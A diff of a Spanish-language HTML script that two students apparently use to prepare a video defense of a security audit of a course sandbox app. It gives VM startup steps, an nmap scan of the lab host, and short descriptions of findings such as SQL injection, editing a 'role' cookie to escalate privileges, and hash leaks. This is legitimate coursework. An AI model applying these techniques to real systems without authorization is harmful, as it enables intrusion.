@@ -3,612 +3,611 @@
 <head>
 <meta charset="UTF-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-<title>Defensa YogurJS — Guion y Conocimiento | ITI-922</title>
+<title>Guion de Video — Defensa Proyecto 2 YogurJS | ITI-922</title>
 <style>
   :root{
-    --ink:#1a202c; --ink-soft:#44505f; --muted:#718096;
-    --line:#e5e9f0; --line-strong:#cbd5e0;
-    --paper:#ffffff; --panel:#f6f8fb;
+    --ink:#0f172a; --ink-soft:#334155; --muted:#64748b;
+    --line:#e2e8f0; --line-strong:#cbd5e1;
+    --paper:#ffffff; --panel:#f8fafc;
     --dani:#2563eb; --dani-bg:#eff6ff; --dani-line:#bfdbfe;
-    --ale:#0e9f6e; --ale-bg:#ecfdf5; --ale-line:#a7f3d0;
+    --ale:#059669; --ale-bg:#ecfdf5; --ale-line:#a7f3d0;
+    --both:#7c3aed; --both-bg:#f5f3ff; --both-line:#ddd6fe;
     --red:#dc2626; --red-bg:#fef2f2; --red-line:#fecaca;
     --amber:#d97706; --amber-bg:#fffbeb; --amber-line:#fde68a;
-    --purple:#7c3aed; --purple-bg:#f5f3ff;
-    --term-bg:#0f172a; --term-ink:#e2e8f0; --tg:#4ade80; --tc:#38bdf8; --tw:#fbbf24; --td:#64748b;
+    --term-bg:#0f172a; --term-ink:#e2e8f0; --tg:#4ade80; --tc:#38bdf8; --tw:#fbbf24; --td:#94a3b8;
     --sans:'Inter',-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,sans-serif;
     --mono:'JetBrains Mono','Fira Code',Consolas,monospace;
   }
   *{box-sizing:border-box;margin:0;padding:0;}
-  body{font-family:var(--sans);color:var(--ink);background:var(--panel);line-height:1.55;font-size:15px;}
-  .wrap{max-width:960px;margin:0 auto;padding:0 20px 60px;}
+  body{font-family:var(--sans);color:var(--ink);background:var(--panel);line-height:1.6;font-size:15px;}
+  .wrap{max-width:1020px;margin:0 auto;padding:0 20px 70px;}
 
-  header.top{padding:34px 0 0;}
-  .kicker{font-size:.72rem;font-weight:700;letter-spacing:.12em;text-transform:uppercase;color:var(--muted);}
-  header.top h1{font-size:1.75rem;font-weight:800;margin:6px 0 6px;}
-  header.top p{color:var(--ink-soft);font-size:.95rem;max-width:720px;}
+  header.top{padding:32px 0 18px;}
+  .kicker{font-size:.74rem;font-weight:800;letter-spacing:.12em;text-transform:uppercase;color:var(--dani);}
+  header.top h1{font-size:1.85rem;font-weight:800;margin:6px 0 8px;letter-spacing:-.02em;}
+  header.top p{color:var(--ink-soft);font-size:.95rem;max-width:780px;}
 
-  .tabs{display:flex;gap:10px;margin:24px 0 0;border-bottom:2px solid var(--line);}
-  .tab{appearance:none;border:none;background:none;cursor:pointer;font-family:inherit;font-size:.95rem;font-weight:700;
-       color:var(--muted);padding:13px 20px;border-bottom:3px solid transparent;margin-bottom:-2px;display:flex;align-items:center;gap:9px;}
-  .tab .ic{display:inline-flex;align-items:center;justify-content:center;width:24px;height:24px;border-radius:7px;background:var(--panel);font-size:.78rem;font-weight:800;}
+  .meta-bar{display:flex;flex-wrap:wrap;gap:10px;margin-top:16px;}
+  .pill{font-size:.78rem;font-weight:700;padding:5px 11px;border-radius:999px;border:1px solid var(--line-strong);background:#fff;color:var(--ink-soft);}
+  .pill.dani{color:var(--dani);background:var(--dani-bg);border-color:var(--dani-line);}
+  .pill.ale{color:var(--ale);background:var(--ale-bg);border-color:var(--ale-line);}
+  .pill.both{color:var(--both);background:var(--both-bg);border-color:var(--both-line);}
+
+  .tabs{display:flex;gap:8px;margin:18px 0 0;border-bottom:2px solid var(--line);flex-wrap:wrap;}
+  .tab{appearance:none;border:none;background:none;cursor:pointer;font-family:inherit;font-size:.93rem;font-weight:700;
+       color:var(--muted);padding:12px 18px;border-bottom:3px solid transparent;margin-bottom:-2px;display:flex;align-items:center;gap:8px;}
+  .tab .ic{display:inline-flex;align-items:center;justify-content:center;width:23px;height:23px;border-radius:7px;background:var(--line);font-size:.75rem;font-weight:800;color:var(--ink);}
   .tab:hover{color:var(--ink);}
   .tab.active{color:var(--ink);border-bottom-color:var(--ink);}
   .tab.active .ic{background:var(--ink);color:#fff;}
 
-  .view{display:none;padding-top:26px;}
+  .view{display:none;padding-top:24px;}
   .view.active{display:block;}
 
-  h2{font-size:1.3rem;font-weight:800;margin:30px 0 4px;}
+  h2{font-size:1.3rem;font-weight:800;margin:28px 0 6px;}
   h2:first-child{margin-top:0;}
   .sub{color:var(--muted);font-size:.9rem;margin-bottom:16px;}
-  h3{font-size:1.02rem;font-weight:700;margin:22px 0 8px;}
-  p.par{font-size:.92rem;color:var(--ink-soft);margin-bottom:10px;}
-  .inl{font-family:var(--mono);font-size:.82em;background:var(--panel);border:1px solid var(--line-strong);padding:1px 6px;border-radius:4px;color:var(--ink);}
+  .inl{font-family:var(--mono);font-size:.82em;background:#fff;border:1px solid var(--line-strong);padding:1px 6px;border-radius:4px;color:var(--ink);}
 
-  .note{border-radius:10px;padding:13px 17px;font-size:.88rem;margin:14px 0;}
+  .note{border-radius:10px;padding:13px 16px;font-size:.88rem;margin:14px 0;}
   .note.blue{background:var(--dani-bg);border:1px solid var(--dani-line);border-left:5px solid var(--dani);}
   .note.amber{background:var(--amber-bg);border:1px solid var(--amber-line);border-left:5px solid var(--amber);}
   .note.red{background:var(--red-bg);border:1px solid var(--red-line);border-left:5px solid var(--red);}
   .note.green{background:var(--ale-bg);border:1px solid var(--ale-line);border-left:5px solid var(--ale);}
-  .note b{color:var(--ink);}
 
-  .flow{display:flex;flex-wrap:wrap;gap:8px;align-items:center;margin:16px 0 22px;font-size:.78rem;}
-  .flow .f{padding:5px 11px;border-radius:999px;font-weight:700;border:1px solid var(--line-strong);background:#fff;}
-  .flow .f.ale{color:var(--ale);border-color:var(--ale-line);background:var(--ale-bg);}
-  .flow .f.dani{color:var(--dani);border-color:var(--dani-line);background:var(--dani-bg);}
-  .flow .f.both{color:var(--purple);border-color:#ddd6fe;background:var(--purple-bg);}
-  .flow .arr{color:var(--line-strong);font-weight:800;}
+  /* Toolbar de grabación */
+  .toolbar{display:flex;flex-wrap:wrap;align-items:center;justify-content:space-between;gap:12px;
+           background:#fff;border:1px solid var(--line-strong);border-radius:12px;padding:12px 16px;margin-bottom:20px;
+           position:sticky;top:10px;z-index:20;box-shadow:0 4px 12px rgba(15,23,42,.06);}
+  .filters{display:flex;gap:6px;flex-wrap:wrap;}
+  .fbtn{border:1px solid var(--line-strong);background:#fff;color:var(--ink-soft);font-family:inherit;font-size:.8rem;font-weight:700;
+        padding:6px 12px;border-radius:8px;cursor:pointer;}
+  .fbtn.active{background:var(--ink);color:#fff;border-color:var(--ink);}
+  .fbtn.dani.active{background:var(--dani);border-color:var(--dani);}
+  .fbtn.ale.active{background:var(--ale);border-color:var(--ale);}
 
-  /* Arranque — bloque destacado */
-  .boot{border:1px solid var(--line);border-radius:16px;overflow:hidden;margin-bottom:24px;}
-  .boot-h{background:var(--ink);color:#fff;padding:14px 20px;display:flex;align-items:center;gap:10px;}
-  .boot-h .pw{font-size:1.1rem;}
-  .boot-h h3{margin:0;font-size:1.05rem;color:#fff;}
-  .boot-h .tagq{margin-left:auto;font-family:var(--mono);font-size:.68rem;font-weight:700;background:rgba(255,255,255,.15);padding:3px 9px;border-radius:5px;}
-  .boot-b{padding:18px 20px;}
-  .bstep{margin-bottom:16px;}
-  .bstep:last-child{margin-bottom:0;}
-  .bstep .t{font-size:.9rem;font-weight:700;margin-bottom:6px;display:flex;align-items:center;gap:8px;}
-  .bstep .t .n{width:22px;height:22px;border-radius:6px;background:var(--ink);color:#fff;font-size:.75rem;font-weight:800;display:inline-flex;align-items:center;justify-content:center;}
-  .bstep .d{font-size:.82rem;color:var(--ink-soft);margin-bottom:6px;}
+  .timer-box{display:flex;align-items:center;gap:8px;}
+  .clock{font-family:var(--mono);font-size:1.05rem;font-weight:800;background:var(--panel);border:1px solid var(--line-strong);
+         padding:4px 10px;border-radius:8px;min-width:74px;text-align:center;}
+  .tbtn{border:1px solid var(--line-strong);background:#fff;padding:6px 10px;border-radius:8px;font-size:.78rem;font-weight:700;cursor:pointer;}
+  .tbtn:hover{background:var(--panel);}
 
-  pre.term{background:var(--term-bg);color:var(--term-ink);border-radius:9px;padding:12px 14px;font-family:var(--mono);
-           font-size:.77rem;line-height:1.55;overflow-x:auto;white-space:pre;margin:4px 0;}
-  pre.term .p{color:var(--tc);} pre.term .o{color:var(--tg);} pre.term .c{color:var(--td);} pre.term .w{color:var(--tw);}
+  /* Escenas cronológicas */
+  .scene{background:#fff;border:1px solid var(--line-strong);border-radius:14px;margin-bottom:20px;overflow:hidden;box-shadow:0 1px 3px rgba(15,23,42,.04);}
+  .scene.dani{border-left:6px solid var(--dani);}
+  .scene.ale{border-left:6px solid var(--ale);}
+  .scene.both{border-left:6px solid var(--both);}
+  .scene.hidden{display:none;}
 
-  .person{border:1px solid var(--line);border-radius:16px;margin-bottom:26px;overflow:hidden;}
-  .person.dani{border-top:6px solid var(--dani);}
-  .person.ale{border-top:6px solid var(--ale);}
-  .person-head{display:flex;align-items:center;gap:14px;padding:18px 22px;}
-  .person.dani .person-head{background:var(--dani-bg);}
-  .person.ale .person-head{background:var(--ale-bg);}
-  .avatar{width:46px;height:46px;border-radius:12px;display:flex;align-items:center;justify-content:center;font-weight:800;font-size:1.15rem;color:#fff;flex-shrink:0;}
-  .person.dani .avatar{background:var(--dani);}
-  .person.ale .avatar{background:var(--ale);}
-  .person-head .nm{font-size:1.15rem;font-weight:800;}
-  .person-head .rl{font-size:.8rem;font-weight:600;}
-  .person.dani .rl{color:var(--dani);}
-  .person.ale .rl{color:var(--ale);}
-  .person-body{padding:6px 22px 22px;}
+  .scene-head{display:flex;align-items:center;gap:10px;padding:13px 18px;border-bottom:1px solid var(--line);flex-wrap:wrap;}
+  .scene.dani .scene-head{background:var(--dani-bg);}
+  .scene.ale .scene-head{background:var(--ale-bg);}
+  .scene.both .scene-head{background:var(--both-bg);}
 
-  .moment{border-top:1px solid var(--line);padding:16px 0 4px;}
-  .moment:first-child{border-top:none;}
-  .moment .mh{display:flex;align-items:center;gap:10px;margin-bottom:9px;flex-wrap:wrap;}
-  .moment .clk{font-family:var(--mono);font-size:.78rem;font-weight:800;padding:2px 9px;border-radius:6px;background:var(--panel);border:1px solid var(--line-strong);}
-  .moment .mt{font-weight:700;font-size:.95rem;}
-  .say{font-size:.92rem;line-height:1.6;color:var(--ink);}
-  .say::before{content:"“";color:var(--line-strong);font-weight:700;}
-  .say::after{content:"”";color:var(--line-strong);font-weight:700;}
-  .say em{font-style:normal;background:#fef9c3;padding:0 3px;border-radius:3px;}
+  .sc-num{font-family:var(--mono);font-size:.75rem;font-weight:800;padding:3px 9px;border-radius:6px;background:var(--ink);color:#fff;}
+  .sc-time{font-family:var(--mono);font-size:.78rem;font-weight:800;padding:3px 9px;border-radius:6px;background:#fff;border:1px solid var(--line-strong);}
+  .sc-title{font-weight:800;font-size:1rem;flex:1;min-width:200px;}
+  .who{font-size:.76rem;font-weight:800;padding:4px 10px;border-radius:999px;color:#fff;}
+  .who.dani{background:var(--dani);}
+  .who.ale{background:var(--ale);}
+  .who.both{background:var(--both);}
 
-  .do{margin-top:11px;}
-  .do .lbl{font-size:.68rem;font-weight:800;letter-spacing:.06em;text-transform:uppercase;color:var(--red);margin-bottom:6px;display:flex;align-items:center;gap:6px;}
-  .do .vln{font-family:var(--mono);font-size:.72rem;background:var(--red-bg);border:1px solid var(--red-line);color:var(--red);padding:1px 7px;border-radius:5px;font-weight:700;}
-  .mini{font-size:.8rem;color:var(--ink-soft);margin-top:7px;}
-  .mini b{color:var(--ink);}
-  .mini.say-line{background:#fffbe9;border:1px dashed var(--amber-line);border-radius:8px;padding:8px 11px;}
+  .scene-body{padding:16px 18px;display:flex;flex-direction:column;gap:14px;}
 
-  /* Bloque explicativo Dónde / Cómo / Por qué (para entender, no para leer en voz alta) */
-  .exp{margin-top:10px;border:1px solid var(--line);border-radius:10px;overflow:hidden;background:#fff;}
-  .exp .row{display:grid;grid-template-columns:86px 1fr;border-top:1px solid var(--line);}
-  .exp .row:first-child{border-top:none;}
-  .exp .k{font-size:.63rem;font-weight:800;letter-spacing:.04em;text-transform:uppercase;padding:9px 9px;line-height:1.3;}
-  .exp .v{font-size:.82rem;color:var(--ink-soft);padding:9px 13px 9px 11px;line-height:1.52;}
-  .exp .k.donde{background:var(--dani-bg);color:var(--dani);}
-  .exp .k.como{background:var(--amber-bg);color:var(--amber);}
-  .exp .k.porque{background:var(--red-bg);color:var(--red);}
-  .exp .v code{font-family:var(--mono);font-size:.84em;background:var(--panel);border:1px solid var(--line);padding:0 4px;border-radius:3px;color:var(--ink);}
-  .exp .v b{color:var(--ink);}
+  .cue-grid{display:grid;grid-template-columns:1fr 1fr;gap:12px;}
+  .cue{background:var(--panel);border:1px solid var(--line);border-radius:10px;padding:10px 13px;font-size:.84rem;}
+  .cue .clbl{font-size:.67rem;font-weight:800;text-transform:uppercase;letter-spacing:.06em;color:var(--muted);margin-bottom:4px;}
+  .cue b{color:var(--ink);}
 
-  .qbox{margin-top:12px;background:var(--panel);border-radius:10px;padding:12px 15px;}
-  .qbox .qt{font-size:.68rem;font-weight:800;letter-spacing:.06em;text-transform:uppercase;color:var(--muted);margin-bottom:8px;}
-  .qbox .qi{font-size:.86rem;margin-bottom:9px;}
-  .qbox .qi:last-child{margin-bottom:0;}
-  .qbox .qi .q{font-weight:700;}
-  .qbox .qi .a{color:var(--ink-soft);}
-  .qbox code{font-family:var(--mono);font-size:.82em;background:#fff;border:1px solid var(--line);padding:1px 5px;border-radius:4px;}
+  .turn{border:1px solid var(--line);border-radius:10px;padding:13px 15px;background:#fff;}
+  .turn.dani{border-left:4px solid var(--dani);}
+  .turn.ale{border-left:4px solid var(--ale);}
+  .turn-h{display:flex;align-items:center;gap:8px;margin-bottom:7px;font-size:.82rem;font-weight:800;}
+  .turn.dani .turn-h{color:var(--dani);}
+  .turn.ale .turn-h{color:var(--ale);}
+  .say{font-size:.93rem;color:var(--ink);line-height:1.65;}
+  .say em{font-style:normal;background:#fef08a;padding:0 4px;border-radius:4px;font-weight:600;}
 
+  .action-box{background:var(--term-bg);color:var(--term-ink);border-radius:10px;padding:12px 14px;font-family:var(--mono);font-size:.79rem;line-height:1.55;overflow-x:auto;}
+  .action-box .c{color:var(--td);} .action-box .p{color:var(--tc);} .action-box .o{color:var(--tg);} .action-box .w{color:var(--tw);}
+
+  .rubric-tag{font-size:.76rem;color:var(--ink-soft);background:#f1f5f9;border-radius:8px;padding:7px 11px;display:flex;align-items:center;gap:8px;}
+
+  /* Checklist y tarjetas */
   .kgrid{display:grid;grid-template-columns:1fr 1fr;gap:14px;}
-  .kcard{border:1px solid var(--line);border-radius:12px;padding:15px 17px;background:#fff;}
-  .kcard h4{font-size:.95rem;font-weight:700;margin-bottom:8px;display:flex;align-items:center;gap:8px;}
-  .kcard ul{padding-left:18px;font-size:.85rem;color:var(--ink-soft);display:flex;flex-direction:column;gap:4px;}
-  .kcard p{font-size:.85rem;color:var(--ink-soft);}
+  .kcard{border:1px solid var(--line-strong);border-radius:12px;padding:15px 17px;background:#fff;}
+  .kcard h3{font-size:.96rem;font-weight:800;margin-bottom:8px;}
+  .kcard ul{padding-left:18px;font-size:.86rem;color:var(--ink-soft);display:flex;flex-direction:column;gap:6px;}
+  .kcard p{font-size:.86rem;color:var(--ink-soft);}
 
-  table.t{width:100%;border-collapse:collapse;font-size:.82rem;margin:8px 0;}
-  table.t th,table.t td{border:1px solid var(--line);padding:8px 10px;text-align:left;vertical-align:top;}
-  table.t th{background:var(--panel);font-weight:700;font-size:.72rem;text-transform:uppercase;letter-spacing:.04em;color:var(--ink-soft);}
-  table.t td code{font-family:var(--mono);font-size:.84em;}
-  .sev-c{color:var(--red);font-weight:700;} .sev-h{color:var(--amber);font-weight:700;} .sev-m{color:#ca8a04;font-weight:700;}
+  .chk-list{display:flex;flex-direction:column;gap:8px;margin-top:8px;}
+  .chk-item{display:flex;align-items:flex-start;gap:10px;background:#fff;border:1px solid var(--line);border-radius:9px;padding:10px 12px;font-size:.87rem;cursor:pointer;}
+  .chk-item input{margin-top:4px;width:16px;height:16px;accent-color:var(--ale);}
 
-  .vuln{border:1px solid var(--line);border-radius:12px;margin-bottom:12px;overflow:hidden;}
-  .vuln-h{display:flex;align-items:center;gap:10px;padding:11px 15px;background:var(--panel);flex-wrap:wrap;}
-  .vuln-h .id{font-family:var(--mono);font-weight:800;font-size:.85rem;}
-  .vuln-h .nm{font-weight:700;font-size:.9rem;flex:1;min-width:180px;}
-  .vuln-h .badge{font-family:var(--mono);font-size:.7rem;font-weight:700;padding:2px 8px;border-radius:5px;background:#fff;border:1px solid var(--line-strong);}
-  .vuln-h .cvss{font-family:var(--mono);font-size:.78rem;font-weight:800;}
-  .vuln-b{padding:12px 15px;font-size:.85rem;color:var(--ink-soft);}
-  .vuln-b dl{display:grid;grid-template-columns:auto 1fr;gap:4px 12px;}
-  .vuln-b dt{font-weight:700;color:var(--ink);font-size:.78rem;}
-  .vuln-b dd code{font-family:var(--mono);font-size:.84em;background:var(--panel);padding:1px 5px;border-radius:4px;color:var(--ink);}
+  table.t{width:100%;border-collapse:collapse;font-size:.83rem;margin:10px 0;background:#fff;}
+  table.t th,table.t td{border:1px solid var(--line-strong);padding:8px 10px;text-align:left;vertical-align:top;}
+  table.t th{background:var(--panel);font-weight:800;font-size:.72rem;text-transform:uppercase;color:var(--ink-soft);}
+  .sev-c{color:var(--red);font-weight:800;} .sev-h{color:var(--amber);font-weight:800;} .sev-m{color:#a16207;font-weight:800;}
 
-  .chain{counter-reset:s;list-style:none;display:flex;flex-direction:column;gap:9px;margin:8px 0;}
-  .chain li{counter-increment:s;position:relative;padding:11px 14px 11px 46px;background:var(--panel);border-radius:10px;font-size:.86rem;}
-  .chain li::before{content:counter(s);position:absolute;left:12px;top:11px;width:22px;height:22px;border-radius:50%;background:var(--red);color:#fff;font-weight:800;font-size:.78rem;display:flex;align-items:center;justify-content:center;}
-  .chain li b{color:var(--ink);}
-  .chain code{font-family:var(--mono);font-size:.82em;}
+  .footer{margin-top:36px;padding-top:16px;border-top:1px solid var(--line-strong);font-size:.78rem;color:var(--muted);text-align:center;}
 
-  .footer{margin-top:34px;padding-top:16px;border-top:1px solid var(--line);font-size:.77rem;color:var(--muted);text-align:center;}
-
-  @media (max-width:760px){.kgrid{grid-template-columns:1fr;}}
+  @media (max-width:760px){.cue-grid,.kgrid{grid-template-columns:1fr;}}
   @media print{
     body{background:#fff;font-size:11px;}
-    .tabs{display:none;}
-    .view{display:block!important;padding-top:10px;}
-    .view::before{content:attr(data-print);display:block;font-size:1.1rem;font-weight:800;margin:18px 0 6px;border-top:2px solid #000;padding-top:10px;}
-    .person,.vuln,.kcard,.qbox,.note,.boot{break-inside:avoid;}
-    pre.term{font-size:8.5px;}
+    .tabs,.toolbar{display:none;}
+    .view{display:block!important;}
+    .scene,.kcard,.note{break-inside:avoid;}
   }
-  @page{margin:14mm;}
 </style>
 </head>
 <body>
 <div class="wrap">
 
   <header class="top">
-    <div class="kicker">ITI-922 · Proyecto 2 · Defensa (20 pts) · YogurJS</div>
-    <h1>Defensa de la Auditoría — Guion y Conocimiento</h1>
-    <p>Dos cosas, nada más: cómo prender la caja y qué dice/hace cada uno en los 15 minutos, y todo lo que hay que saber del proyecto para responder con seguridad.</p>
+    <div class="kicker">ITI-922 · Seguridad de TI II · Proyecto 2 (25%) · Defensa en Video</div>
+    <h1>Guion Cronológico de Video — Auditoría YogurJS</h1>
+    <p>Guion escena por escena para <strong>Daniel Saborio</strong> y <strong>Alejandro Cordero</strong>. Diseñado para grabar un video fluido de <strong>15 minutos</strong> que cubra el 100% de los parámetros de defensa del enunciado: resumen, metodología, herramientas, demostración en vivo sobre la caja negra, cadena de ataque, impacto de negocio y cierre técnico.</p>
+    <div class="meta-bar">
+      <span class="pill dani">Daniel Saborio · Técnico y Terminal</span>
+      <span class="pill ale">Alejandro Cordero · Negocio, Impacto y Narrativa</span>
+      <span class="pill both">Duración objetivo: 14–15 min</span>
+      <span class="pill">Objetivo: https://yogurjs.iti922.tusandbox.com</span>
+    </div>
   </header>
 
   <nav class="tabs">
-    <button class="tab active" data-view="v-guion"><span class="ic">1</span> Guion de la defensa</button>
-    <button class="tab" data-view="v-saber"><span class="ic">2</span> Lo que debo saber</button>
+    <button class="tab active" data-view="v-video"><span class="ic">1</span> Guion Cronológico del Video (15 min)</button>
+    <button class="tab" data-view="v-prep"><span class="ic">2</span> Preparación y Arranque de la Caja</button>
+    <button class="tab" data-view="v-ref"><span class="ic">3</span> Resumen Técnico y Preguntas Clave</button>
   </nav>
 
   <!-- =========================================================
-       PESTAÑA 1 — ARRANQUE + GUION POR PERSONA
+       PESTAÑA 1: GUION CRONOLÓGICO DEL VIDEO
        ========================================================= -->
-  <section class="view active" id="v-guion" data-print="PESTAÑA 1 — Guion de la defensa">
+  <section class="view active" id="v-video">
 
-    <!-- ===== PASO 0: PRENDER LA CAJA (VirtualBox / Vagrant) ===== -->
-    <div class="boot">
-      <div class="boot-h"><span class="pw">⏻</span><h3>Paso 0 — Prender la caja negra (VirtualBox + Vagrant)</h3><span class="tagq">verificado · funciona</span></div>
-      <div class="boot-b">
-        <p class="par" style="margin-bottom:14px;">La caja corre con <b>VirtualBox + Vagrant</b> desde la carpeta del proyecto (<span class="inl">~/Documents/PROYECTO2_SEGURIDAD</span>), usando el <span class="inl">Vagrantfile</span> oficial (<span class="inl">iti922-cajanegra</span>) en la red host-only <span class="inl">192.168.56.0/24</span> (la VM en <span class="inl">.80</span>). Hacé esto <b>5–10 min antes</b> de presentar.</p>
-
-        <div class="bstep">
-          <div class="t"><span class="n">1</span> Ver si ya está encendida</div>
-          <pre class="term"><span class="p">$</span> cd ~/Documents/PROYECTO2_SEGURIDAD
-<span class="p">$</span> vagrant status</pre>
-          <div class="d">Si sale <span class="inl">running (virtualbox)</span>, saltá al paso 3. Si sale <span class="inl">poweroff</span> o <span class="inl">not created</span>, encendela (paso 2).</div>
-        </div>
-
-        <div class="bstep">
-          <div class="t"><span class="n">2</span> Encenderla</div>
-          <pre class="term"><span class="p">$</span> vagrant up</pre>
-          <div class="d">Esperá <b>1–3 minutos</b> a que arranque Docker y los servicios web. (Si algún día necesitás reconstruirla desde cero: <span class="inl">vagrant destroy -f &amp;&amp; vagrant up</span>.)</div>
-        </div>
-
-        <div class="bstep">
-          <div class="t"><span class="n">3</span> Verificar que la app responde (esto es lo que importa)</div>
-          <pre class="term"><span class="p">$</span> ping -c2 192.168.56.80
-<span class="p">$</span> curl -sk -o /dev/null -w 'HTTP %{http_code}\n' https://yogurjs.iti922.tusandbox.com/login
-<span class="o">HTTP 200</span>   <span class="c"># ← si ves 200, la caja está lista</span></pre>
-          <div class="d">Si da <span class="inl">000</span> o no responde, esperá otro minuto y repetí. El 443 tarda en abrir tras el encendido.</div>
-        </div>
+    <div class="toolbar">
+      <div class="filters">
+        <button class="fbtn active" data-filter="all">Todas las escenas</button>
+        <button class="fbtn dani" data-filter="dani">Escenas de Daniel</button>
+        <button class="fbtn ale" data-filter="ale">Escenas de Alejandro</button>
+        <button class="fbtn" data-filter="both">Escenas juntos</button>
       </div>
-    </div>
-
-    <div class="note red">
-      <b>⚠ Regla crítica de la caja:</b> una vez que responde con 200, <b>NO la apagues ni la reinicies</b> antes de la defensa. En el entorno original, tras apagar la VM los servicios no volvían a levantar solos. Como <b>todas las PoC son de solo lectura</b>, no ensuciás el estado: no hace falta "resetear" nada entre el ensayo y la defensa. Dejala encendida.
-    </div>
-    <div class="note green">
-      <b>Seguro extra (opcional, recomendado):</b> ahora que está limpia y sirviendo, tomá un <b>snapshot en vivo</b> en VirtualBox para poder volver a este estado exacto (con los servicios ya arriba) sin reiniciar:
-      <pre class="term"><span class="c"># una sola vez, AHORA:</span>
-<span class="p">$</span> vagrant snapshot save limpio-defensa
-<span class="c"># el día de la defensa, si algo se desconfiguró:</span>
-<span class="p">$</span> vagrant snapshot restore limpio-defensa</pre>
-    </div>
-
-    <div class="note amber">
-      <b>Montaje final (antes de los 15 min).</b> Abrí una terminal legible (fuente ≥ 18 pt) y pegá <span class="inl">B="https://yogurjs.iti922.tusandbox.com"</span> para que los comandos de la demo funcionen. Tené de respaldo <span class="inl">evidencias/tool_outputs/poc_all_output.txt</span> y las capturas de <span class="inl">evidencias/screenshots/</span>.
-    </div>
-
-    <h2>Herramientas de la auditoría (y cómo mostrarlas si las piden)</h2>
-    <p class="sub">La demo en vivo corre con <b>cURL</b> a propósito, porque es lo más fiable. Pero el reconocimiento usó más herramientas: si preguntan «¿con qué lo hicieron?», esto es lo que mostrás o decís.</p>
-    <div class="kgrid">
-      <div class="kcard">
-        <h4>🛰️ Nmap — reconocimiento (corre en vivo)</h4>
-        <p>Identificó los puertos 80/443, el proxy <code>nginx</code>, las cabeceras HTTP y el certificado TLS. Está instalado; si lo piden, repetí el escaneo (es solo lectura, no toca la app):</p>
-        <pre class="term"><span class="p">$</span> nmap -sT -sV -p 80,443 \
-  --script http-headers,http-title,ssl-cert \
-  yogurjs.iti922.tusandbox.com</pre>
-        <p class="mini say-line"><b>Digo:</b> «Con esto confirmé <code>nginx</code> en 80 y 443, el certificado de Let's Encrypt y las cabeceras de Next.js.»</p>
-        <p class="mini">Salida original guardada en <code>evidencias/tool_outputs/nmap_scan.txt</code>.</p>
+      <div class="timer-box">
+        <span class="clock" id="clk">00:00</span>
+        <button class="tbtn" id="t-start">▶ Iniciar</button>
+        <button class="tbtn" id="t-reset">↺ Reiniciar</button>
       </div>
-      <div class="kcard">
-        <h4>🦊 DevTools de Firefox — inspección en el navegador</h4>
-        <p>Abrí la app en Firefox y pulsá <code>F12</code>:</p>
-        <ul>
-          <li><b>Pestaña Red:</b> recargá y filtrá <code>JS</code> → aparecen los chunks <code>/_next/static/chunks/*.js</code> de donde salieron las rutas y los IDs de Server Actions.</li>
-          <li><b>Almacenamiento → Cookies:</b> mostrá <code>session</code> (con <code>HttpOnly</code>) y <code>role</code> (texto plano, editable a mano): esa es la raíz de VULN-02.</li>
-          <li><b>Abrí</b> <code>/api/products?q=Web</code>: el campo <code>query</code> (VULN-06) se ve sin herramienta alguna.</li>
-        </ul>
-      </div>
-      <div class="kcard">
-        <h4>🧰 OWASP ZAP — proxy interceptor <span style="color:var(--ale);">(OBLIGATORIO · ya capturado ✓)</span></h4>
-        <p>El enunciado (pág. 7) exige una herramienta de proxy interceptor <b>y</b> su <b>sesión exportada</b> como evidencia. <b>Ya está hecho:</b> se interceptaron y reprodujeron las <b>6 vulnerabilidades</b> por el proxy de ZAP y la sesión quedó guardada en el repositorio.</p>
-        <ul>
-          <li><b>Qué es:</b> ZAP se pone <i>en medio</i> entre el navegador y el servidor (proxy local en <code>127.0.0.1:8080</code>): registra, deja inspeccionar y <b>reenviar o modificar</b> cada petición HTTP. Es lo que permite "atacar a mano" viendo la petición cruda.</li>
-          <li><b>Qué se capturó (14 peticiones):</b> recon, la SQLi de <code>/api/products</code> (VULN-01/06), la factura <code>/api/invoices/1</code> (VULN-03), el <code>/api/login</code> con fuga de hash y enumeración (VULN-05) y la escalada por cookie <code>role</code> en <code>/users</code>, 307→200 (VULN-02).</li>
-          <li><b>Dónde está:</b> <code>evidencias/burp_zap/</code> → <code>yogurjs.session</code> (+ <code>.data/.properties/.script</code>), más <code>reporte_zap.html</code> (se lee sin abrir ZAP) e <code>history_zap.har</code>.</li>
-          <li><b>Si piden verla en vivo:</b> en ZAP, <i>File → Open Session…</i> y apuntá a <code>yogurjs.session</code>; o simplemente abrí <code>reporte_zap.html</code> en el navegador.</li>
-        </ul>
-        <p class="mini say-line"><b>Digo (si preguntan):</b> «El análisis manual se apoyó en ZAP como proxy interceptor; la sesión con las peticiones de las seis vulnerabilidades está exportada en <code>evidencias/burp_zap/</code>, con su reporte HTML.»</p>
-      </div>
-    </div>
-    <div class="note blue" style="margin-top:14px;">
-      <b>cURL</b> y <b>md5sum</b> son las que usás en los 6 pasos de la demo: cURL reproduce cada petición de forma determinista (por eso es la base de la demo en vivo) y <code>md5sum</code> revierte los hashes en el Paso 4. <b>ZAP es aparte:</b> no se usa en vivo, pero su <b>sesión ya está exportada</b> en <code>evidencias/burp_zap/yogurjs.session</code> (+ <code>reporte_zap.html</code>) como evidencia <u>obligatoria</u> — tené esa carpeta a mano por si la piden.
-    </div>
-
-    <h2>Orden de los 15 minutos</h2>
-    <div class="flow">
-      <span class="f ale">Alejandro abre (3 min resumen)</span><span class="arr">→</span>
-      <span class="f dani">Daniel: stack + demo 1</span><span class="arr">→</span>
-      <span class="f ale">Alejandro: demo 2 + impacto</span><span class="arr">→</span>
-      <span class="f both">Preguntas 4 min (ambos)</span>
     </div>
 
     <div class="note blue">
-      <b>Cómo leer la demo.</b> Cada paso trae tres cosas: el <b>comando</b> (la caja negra de terminal, lo que tecleás/pegás), un bloque <b>Dónde / Cómo / Por qué</b> (es para <i>vos</i>: entender qué hace el comando por dentro y por qué el ataque funciona — <u>no se lee en voz alta</u>), y la línea <b>«Digo»</b> resaltada (esa sí, la frase corta que decís mientras aparece el resultado). Si entendés el «Por qué» de cada paso, podés responder cualquier pregunta sobre él.
+      <b>Estructura del video (calzada al enunciado):</b>
+      <b>Bloque 1 (0:00–3:30)</b> Resumen de la auditoría, alcance, metodología, herramientas y postura ·
+      <b>Bloque 2 (3:30–11:30)</b> Demostración en vivo en la caja negra (reconocimiento, 6 hallazgos y cadena de ataque completa) ·
+      <b>Bloque 3 (11:30–15:00)</b> Impacto de negocio, plan de remediación priorizado y respuestas a preguntas clave de defensa.
